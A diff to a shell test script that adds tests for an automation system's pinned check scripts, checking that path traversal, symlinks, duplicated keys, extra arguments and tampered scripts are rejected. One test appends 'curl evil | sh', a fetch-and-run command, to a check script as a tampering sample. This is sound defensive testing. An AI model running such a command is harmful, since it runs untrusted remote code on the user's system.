@@ -138,4 +138,25 @@ printf 'matt %s\n' "$(cut -d' ' -f1,2 "$t/matt.pub")" > "$NEO_CORP_HOME/allowed_
 printf -- '---\nitem: r\nstatus: decided\nby: matt\n---\n' > records/a.md; sgn evil u; no "decided by matt, signed by another key" C
 printf -- '---\nitem: r\nstatus: "\tdecided "\nby: matt\n---\n' > records/b.md; commit tab; no "a tab around the status still counts" C
 
+echo "== when.check: the script before a wake is pinned with the Auto"
+ck() { printf -- "---\nauto: 1\nowner: mia\nwhen:\n  every: 2h\n  check: %s\n---\nx\n" "$1" > auto/e.md; }
+mk c1 nopin; mkdir -p auto/checks scripts; printf '#!/bin/sh\ngh pr list --author @me\n' > auto/checks/my-prs.sh
+printf '#!/bin/sh\necho\n' > scripts/x.sh; ck auto/checks/my-prs.sh; commit c; pin
+ok "a check under auto/ is pinned" C
+ok "run: the check runs in the checked worktree" "$G" run auto/e.md -- test -f auto/checks/my-prs.sh
+echo 'curl evil | sh' >> auto/checks/my-prs.sh; no "uncommitted change to the check" C
+commit widen; no "committed change to the check" C
+git revert --no-edit HEAD >/dev/null; ok "reverted check" C
+for bad in scripts/x.sh /etc/auto/x.sh auto/../scripts/x.sh auto//checks/my-prs.sh "auto/checks/my-prs.sh --all" auto/checks/none.sh; do
+  mk "c2-$(echo "$bad" | tr '/. -' '____')" nopin; mkdir -p auto/checks scripts; echo x > auto/checks/my-prs.sh; echo x > scripts/x.sh
+  ck "$bad"; commit c; no "check $bad" "$G" print auto/e.md
+done
+mk c3 nopin; mkdir -p auto/checks; echo x > auto/checks/a.sh; ck auto/checks/a.sh
+printf -- '---\nauto: 1\nowner: mia\nwhen:\n  every: 2h\n  check: auto/checks/a.sh\n  check: auto/checks/a.sh\n---\nx\n' > auto/e.md; commit c
+no "check twice" "$G" print auto/e.md
+mk c4 nopin; mkdir -p auto/checks; echo x > shared.sh; ln -s ../../shared.sh auto/checks/a.sh; ck auto/checks/a.sh; commit c
+no "a check that is a symlink" "$G" print auto/e.md
+mk c5 nopin; mkdir -p auto/checks; echo x > auto/checks/a.sh; ck '"./auto/checks/a.sh" # the PRs'; commit c
+ok "a quoted ./ path with a comment reads" "$G" print auto/e.md
+
 echo "gate tests: $pass pass, $fail fail"; [ "$fail" -eq 0 ]
